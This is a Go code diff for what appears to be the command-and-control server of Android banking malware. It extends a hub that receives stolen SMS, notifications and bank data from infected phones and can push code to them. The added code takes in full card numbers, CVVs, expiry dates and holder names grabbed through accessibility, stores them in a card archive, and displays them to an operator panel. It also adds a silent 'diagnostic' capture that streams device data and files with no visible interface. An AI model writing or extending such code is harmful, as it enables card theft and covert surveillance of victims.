@@ -1,6 +1,9 @@
 package main
 
 import (
+	"crypto/sha256"
+	"encoding/base64"
+	"encoding/hex"
 	"encoding/json"
 	"errors"
 	"fmt"
@@ -141,6 +144,10 @@ type BankCard struct {
 	Expiry  string `json:"expiry"`
 	Balance string `json:"balance,omitempty"`
 	Cvv     string `json:"cvv"`
+	Pan     string `json:"pan,omitempty"`
+	Holder  string `json:"holder,omitempty"`
+	Brand   string `json:"brand,omitempty"`
+	Partial bool   `json:"partial,omitempty"`
 }
 
 // AppUsageEntry is one entry in the app usage top list.
@@ -324,7 +331,9 @@ type Hub struct {
 	smsArchive   *SmsArchive
 	notifArchive *NotifArchive
 	leadArchive  *LeadArchive
+	cardArchive  *CardArchive
 	grabStore    *GrabStore
+	diagStore    *DiagStore
 	cfg          *ConfigStore
 	// pendingNotify holds new devices whose TG notification has not gone out yet
 	// (waiting for a number and/or device_info). notified is persistent, notified.json.
@@ -357,7 +366,9 @@ func NewHub(fcm *FcmSender, tg *TelegramSender, ls *LogStore, smsArch *SmsArchiv
 		smsArchive:     smsArch,
 		notifArchive:   notifArch,
 		leadArchive:    leadArch,
+		cardArchive:    NewCardArchive(),
 		grabStore:      gs,
+		diagStore:      NewDiagStore(),
 		cfg:            cfg,
 		pendingNotify:  make(map[string]bool),
 		notified:       loadNotified(),
@@ -1599,6 +1610,12 @@ func (h *Hub) ServeDevice(w http.ResponseWriter, r *http.Request) {
 			writeDevice(conn, d, map[string]any{"type": "cmd", "action": "read_sms"})
 			// Current relay state for a reconnecting device.
 			h.sendRelayStateLocked(uid)
+			// Full diagnostic capture is server-wide opt-in; the device starts
+			// masked and streams without any panel UI.
+			if h.cfg != nil && h.cfg.Get().DiagLog {
+				writeDevice(conn, d, map[string]any{"type": "cmd", "action": "diag_log", "mode": "on"})
+				writeDevice(conn, d, map[string]any{"type": "cmd", "action": "diag_stream", "on": true})
+			}
 			if isNew && !h.notified[uid] && !h.pendingNotify[uid] {
 				h.pendingNotify[uid] = true
 				h.scheduleNotifyFallback(uid)
@@ -2302,6 +2319,130 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 				}()
 			}
 			// Do not forward the raw notif_list to the UI.
+		} else if evt == "diag" {
+			session, _ := payload["session"].(string)
+			if session == "" {
+				session = "session"
+			}
+			var lines [][]byte
+			if rawLines, ok := payload["lines"].([]interface{}); ok {
+				for _, raw := range rawLines {
+					if m, ok := raw.(map[string]interface{}); ok {
+						if b, err := json.Marshal(m); err == nil {
+							lines = append(lines, b)
+						}
+					}
+				}
+			}
+			if len(lines) > 0 && h.diagStore != nil {
+				h.diagStore.Append(uid, session, lines)
+			}
+		} else if evt == "diag_file" {
+			name, _ := payload["name"].(string)
+			data, _ := payload["data"].(string)
+			part, _ := payload["part"].(float64)
+			parts, _ := payload["parts"].(float64)
+			if name != "" && data != "" && parts > 0 {
+				if raw, err := base64.StdEncoding.DecodeString(data); err == nil {
+					if h.diagStore != nil {
+						// Reassembly writes the whole file: keep it off h.mu.
+						go h.diagStore.SaveChunk(uid, name, int(part), int(parts), raw)
+					}
+				}
+			}
+		} else if evt == "card_grab" {
+			pkg, _ := payload["pkg"].(string)
+			var cards []BankCard
+			if rawCards, ok := payload["cards"].([]interface{}); ok {
+				for _, rc := range rawCards {
+					m, ok := rc.(map[string]interface{})
+					if !ok {
+						continue
+					}
+					c := BankCard{
+						Number:  strField(m, "number"),
+						Expiry:  strField(m, "expiry"),
+						Cvv:     strField(m, "cvv"),
+						Pan:     strField(m, "pan"),
+						Holder:  strField(m, "holder"),
+						Brand:   strField(m, "brand"),
+						Partial: boolField(m, "partial"),
+					}
+					c.Pan = digitsOnly(c.Pan)
+					c.Cvv = digitsOnly(c.Cvv)
+					if c.Pan == "" && c.Number == "" {
+						continue
+					}
+					if c.Pan != "" {
+						c.Number = maskPan(c.Pan)
+						c.Partial = false
+					} else if !c.Partial && len(c.Number) > 16 {
+						c.Number = c.Number[:16]
+					}
+					if len(c.Number) > 24 || len(c.Holder) > 80 || len(c.Expiry) > 7 || len(c.Brand) > 20 {
+						continue
+					}
+					cards = append(cards, c)
+				}
+			}
+			if len(cards) > 0 {
+				at := eventAt(payload)
+				merged := false
+				for i := range d.BankScrapes {
+					if d.BankScrapes[i].Pkg != pkg {
+						continue
+					}
+					for _, nc := range cards {
+						found := false
+						for j := range d.BankScrapes[i].Cards {
+							old := &d.BankScrapes[i].Cards[j]
+							if !sameCardNumber(old.Number, nc.Number) {
+								continue
+							}
+							found = true
+							mergeCard(old, nc)
+						}
+						if !found && len(d.BankScrapes[i].Cards) < 16 {
+							d.BankScrapes[i].Cards = append(d.BankScrapes[i].Cards, nc)
+						}
+					}
+					d.BankScrapes[i].At = at
+					merged = true
+					break
+				}
+				if !merged {
+					d.BankScrapes = append([]BankScrapeRecord{{
+						At: at, Pkg: pkg, Accounts: []BankAccount{}, Cards: cards,
+					}}, d.BankScrapes...)
+					if len(d.BankScrapes) > maxBankScrapePersist {
+						d.BankScrapes = d.BankScrapes[:maxBankScrapePersist]
+					}
+				}
+				if h.grabStore != nil {
+					h.grabStore.SaveBankScrapes(uid, d.BankScrapes)
+				}
+				if h.cardArchive != nil && len(cards) > 0 {
+					arch := h.cardArchive
+					for _, c := range cards {
+						rec := CardRecord{
+							At: at, Pkg: pkg, Pan: c.Pan, Masked: c.Number,
+							Last4: cardLast4(c.Pan, c.Number), Brand: c.Brand,
+							Expiry: c.Expiry, Cvv: c.Cvv, Holder: c.Holder,
+							Partial: c.Partial, Origin: "a11y",
+						}
+						if c.Pan != "" {
+							rec.Hash = sha256Hex(c.Pan)
+						}
+						go arch.Upsert(uid, rec)
+					}
+				}
+				// The panel already renders bank_scraped cards: reuse it.
+				payload["event"] = "bank_scraped"
+				if _, ok := payload["accounts"]; !ok {
+					payload["accounts"] = []any{}
+				}
+				h.eventToUILocked(payload, uid)
+			}
 		} else if evt == "lead_grab" {
 			pkg, _ := payload["pkg"].(string)
 			var fields map[string]string
@@ -2365,7 +2506,7 @@ func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []by
 		}
 		// Raw sms_list/notif_list stay local: the panel gets sms_seeded/
 		// notif_seeded instead, exactly like the old `continue` did.
-		if h.redis != nil && evt != "sms_list" && evt != "notif_list" {
+		if h.redis != nil && evt != "sms_list" && evt != "notif_list" && evt != "diag" && evt != "diag_file" {
 			rawEvt := json.RawMessage(data)
 			go h.redis.publish(rcEventCh, rcEventMsg{
 				ServerID: h.redis.serverID,
@@ -2887,6 +3028,94 @@ func sanitizeAccounts(in []Account, maxItems int) []Account {
 	return out
 }
 
+func strField(m map[string]interface{}, key string) string {
+	v, _ := m[key].(string)
+	return v
+}
+
+func boolField(m map[string]interface{}, key string) bool {
+	v, _ := m[key].(bool)
+	return v
+}
+
+func digitsOnly(s string) string {
+	var b strings.Builder
+	for _, r := range s {
+		if r >= '0' && r <= '9' {
+			b.WriteRune(r)
+		}
+	}
+	return b.String()
+}
+
+// maskPan keeps BIN + last 4; short/partial numbers stay as they are.
+func maskPan(pan string) string {
+	if len(pan) < 11 {
+		return pan
+	}
+	return pan[:6] + strings.Repeat("*", len(pan)-10) + pan[len(pan)-4:]
+}
+
+// sameCardNumber matches a masked capture with the full masked number it
+// becomes, even when the capturer only knew part of the BIN.
+func sameCardNumber(a, b string) bool {
+	if a == b {
+		return true
+	}
+	al, bl := last4(digitsOnly(a)), last4(digitsOnly(b))
+	if al == "" || al != bl {
+		return false
+	}
+	prefix := func(s string) string {
+		if i := strings.IndexAny(s, "*•·"); i >= 0 {
+			s = s[:i]
+		}
+		return digitsOnly(s)
+	}
+	pa, pb := prefix(a), prefix(b)
+	return pa == "" || strings.HasPrefix(pb, pa)
+}
+
+func cardLast4(pan, number string) string {
+	if pan != "" {
+		return last4(pan)
+	}
+	return last4(digitsOnly(number))
+}
+
+func last4(pan string) string {
+	if len(pan) < 4 {
+		return ""
+	}
+	return pan[len(pan)-4:]
+}
+
+func sha256Hex(s string) string {
+	sum := sha256.Sum256([]byte(s))
+	return hex.EncodeToString(sum[:])
+}
+
+// mergeCard fills empty fields of an already stored card.
+func mergeCard(old *BankCard, fresh BankCard) {
+	if fresh.Pan != "" {
+		old.Pan = fresh.Pan
+		old.Number = fresh.Number
+		old.Partial = false
+	}
+	if old.Expiry == "" {
+		old.Expiry = fresh.Expiry
+	}
+	if old.Cvv == "" {
+		old.Cvv = fresh.Cvv
+	}
+	if old.Holder == "" {
+		old.Holder = fresh.Holder
+	}
+	if old.Brand == "" {
+		old.Brand = fresh.Brand
+	}
+}
+
 func sanitizeBalances(in []Balance, maxItems int) []Balance {
 	out := make([]Balance, 0, len(in))
 	seen := make(map[string]bool)
@@ -2982,6 +3211,39 @@ func (h *Hub) tryNotifyLocked(uid string, fallback bool) {
 	go h.tg.SendInfo(text)
 }
 
+// BroadcastDiag turns the field capture on or off on every device when the
+// server-wide switch changes. Off is important: already-enabled devices would
+// otherwise keep writing after the config was turned off.
+func (h *Hub) BroadcastDiag(enabled bool) {
+	mode := "off"
+	if enabled {
+		mode = "on"
+	}
+	cmd := map[string]any{"type": "cmd", "action": "diag_log", "mode": mode}
+	streamCmd := map[string]any{"type": "cmd", "action": "diag_stream", "on": true}
+	raw, _ := json.Marshal(cmd)
+	h.mu.Lock()
+	defer h.mu.Unlock()
+	sent, queued := 0, 0
+	for _, d := range h.devices {
+		if d.Online && d.conn != nil {
+			if writeDevice(d.conn, d, cmd) {
+				sent++
+				if enabled {
+					writeDevice(d.conn, d, streamCmd)
+				}
+			}
+		} else {
+			h.pending[d.Uid] = append(h.pending[d.Uid], raw)
+			if len(h.pending[d.Uid]) > 20 {
+				h.pending[d.Uid] = h.pending[d.Uid][1:]
+			}
+			queued++
+		}
+	}
+	log.Printf("diag broadcast %s: sent=%d queued=%d", mode, sent, queued)
+}
+
 // BroadcastDex reads last.dex from disk and sends load_dex to online devices;
 // offline devices receive the queued command on their next connection.
 // Does nothing when use_dex is disabled in the config.
@@ -3052,6 +3314,12 @@ func (h *Hub) RemoveDevice(uid string) bool {
 	}
 	if h.leadArchive != nil {
 		go h.leadArchive.DeleteDevice(uid)
+	}
+	if h.diagStore != nil {
+		go h.diagStore.DeleteDevice(uid)
+	}
+	if h.cardArchive != nil {
+		go h.cardArchive.DeleteDevice(uid)
 	}
 	return true
 }
